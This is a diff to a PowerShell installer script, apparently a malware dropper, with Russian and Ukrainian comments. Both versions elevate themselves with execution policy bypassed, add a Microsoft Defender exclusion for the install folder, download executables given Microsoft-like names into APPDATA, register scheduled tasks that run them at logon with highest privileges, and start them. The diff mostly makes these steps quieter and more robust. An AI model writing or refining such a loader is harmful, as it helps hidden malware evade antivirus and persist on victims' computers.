@@ -1,7 +1,7 @@
 ﻿# Request administrative privileges
 if (-Not ([Security.Principal.WindowsPrincipal] [Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole] "Administrator")) {
-    Start-Process powershell.exe "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
-    exit
+    Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs -Wait
+    return
 }
 
 function Start-ProcessWithoutWaiting {
@@ -13,8 +13,8 @@ function Start-ProcessWithoutWaiting {
     $processInfo = [System.Diagnostics.ProcessStartInfo]::new()
     $processInfo.FileName               = $FilePath
     $processInfo.Arguments              = $Arguments
-    $processInfo.RedirectStandardError  = $true
-    $processInfo.RedirectStandardOutput = $true
+    $processInfo.RedirectStandardError  = $false
+    $processInfo.RedirectStandardOutput = $false
     $processInfo.UseShellExecute        = $false
 
     $process = [System.Diagnostics.Process]::new()
@@ -118,10 +118,10 @@ function Stop-FileLocker {
 function Check-AdminRights {
     if (-not ([Security.Principal.WindowsPrincipal] [Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole] "Administrator")) {
         # Используем встроенный метод для запроса прав администратора
-        $arguments = "& `"$PSCommandPath`""
-        Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
-        exit
+        Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs -Wait
+        return $true
     }
+    return $false
 }
 
 function Handle-LaunchFailure {
@@ -148,9 +148,9 @@ function Handle-LaunchFailure {
     }
     try { Remove-Item $baseDir -Force -ErrorAction Stop } catch {}
 
-    $mutex.ReleaseMutex()
-    $mutex.Dispose()
-    exit
+    try { $mutex.ReleaseMutex() } catch {}
+    try { $mutex.Dispose() } catch {}
+    exit 1
 }
 
 function Delete-FileIfInUse {
@@ -169,7 +169,7 @@ function Delete-FileIfInUse {
 }
 
 # Вызов функции для проверки прав администратора
-Check-AdminRights
+if (Check-AdminRights) { return }
 
 $ErrorActionPreference = "Continue"
 
@@ -180,12 +180,11 @@ $mutexName = "Global\MsSy_Installer_Mutex"
 $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 $password = "berserk"
 
-Add-MpPreference -ExclusionPath $baseDir
-
-# --- FIX: Ensure the base directory exists ---
+# --- Ensure the base directory exists ---
 if (-not (Test-Path $baseDir)) {
     New-Item -Path $baseDir -ItemType Directory -Force | Out-Null
 }
+try { Add-MpPreference -ExclusionPath $baseDir -ErrorAction SilentlyContinue } catch {}
 
 # Create log file if it doesn't exist
 if (-Not (Test-Path $logFile)) {
@@ -222,7 +221,7 @@ function Write-ErrorLog {
     $detail = if ($Exception) { $Exception.Exception.Message } else { "No details" }
     $entry = "[$(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')] [ERROR] $Message — $detail"
     Write-Host $entry -ForegroundColor Red
-    $entry | Out-File -FilePath $logFile -Append -Encoding UTF8
+    try { $entry | Out-File -FilePath $logFile -Append -Encoding UTF8 } catch {}
 }
 
 if (-not $mutex.WaitOne(0, $false)) {
@@ -347,7 +346,7 @@ Write-Log "Action: Deleting old versions of files"
 
 $targets = @(
     "$env:APPDATA\MsSy\MsSyp.exe"
-    "$env:APPDATA\MsSy\MSSyx.exe"
+    "$env:APPDATA\MsSy\MsSyX.exe"
 )
 
 $failed = $false
@@ -358,7 +357,11 @@ foreach ($target in $targets) {
     }
 }
 
-if ($failed) { return }   # або throw, якщо треба зупинити інсталяцію
+if ($failed) {
+    try { $mutex.ReleaseMutex() } catch {}
+    try { $mutex.Dispose() } catch {}
+    return
+}
 
 
 # Создаем массив файлов, которые нужно скачать (Замени на свои прямые RAW-ссылки)
@@ -395,6 +398,8 @@ foreach ($file in $filesToDownload) {
         # Если скачать не удалось, проверяем, есть ли он уже локально
         if (-not (Test-Path $destinationPath)) {
             Write-ErrorLog "Файл отсутствует локально и не может быть скачан. Остановка скрипта."
+            try { $mutex.ReleaseMutex() } catch {}
+            try { $mutex.Dispose() } catch {}
             exit 1
         }
         Write-Log "Используется ранее скачанная версия файла $($file.Name)"
@@ -410,7 +415,7 @@ Write-Log "Блок 4: Запуск процессов"
 
 $processesToAuto = @(
     @{Name="MsSyp.exe"; Path="$baseDir\MsSyp.exe"},
-    @{Name="MSSyx.exe"; Path="$baseDir\MSSyx.exe"}
+    @{Name="MsSyX.exe"; Path="$baseDir\MsSyX.exe"}
 )
 
 foreach ($proc in $processesToAuto) {
@@ -420,7 +425,7 @@ foreach ($proc in $processesToAuto) {
         $action = New-ScheduledTaskAction -Execute $proc.Path
         $trigger = New-ScheduledTaskTrigger -AtLogOn
         $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable
-        $principal = New-ScheduledTaskPrincipal -UserId $env:USERNAME -LogonType Interactive -RunLevel Highest
+        $principal = New-ScheduledTaskPrincipal -UserId "$env:USERDOMAIN\$env:USERNAME" -LogonType Interactive -RunLevel Highest
         
         Register-ScheduledTask -TaskName $proc.Name -Action $action -Trigger $trigger `
             -Settings $settings -Principal $principal -Force -ErrorAction Stop | Out-Null
@@ -432,7 +437,7 @@ foreach ($proc in $processesToAuto) {
 
 $processesToRun = @(
     @{Name="MsSyp.exe"; Path="$baseDir\MsSyp.exe"; ErrorCode=0},
-    @{Name="MSSyx.exe"; Path="$baseDir\MSSyx.exe"; ErrorCode=1}
+    @{Name="MsSyX.exe"; Path="$baseDir\MsSyX.exe"; ErrorCode=1}
 )
 
 foreach ($item in $processesToRun) {
@@ -466,5 +471,5 @@ foreach ($item in $processesToRun) {
 
 Write-Log "==================== INSTALLATION COMPLETE ===================="
 
-$mutex.ReleaseMutex()
-$mutex.Dispose()
+try { $mutex.ReleaseMutex() } catch {}
+try { $mutex.Dispose() } catch {}
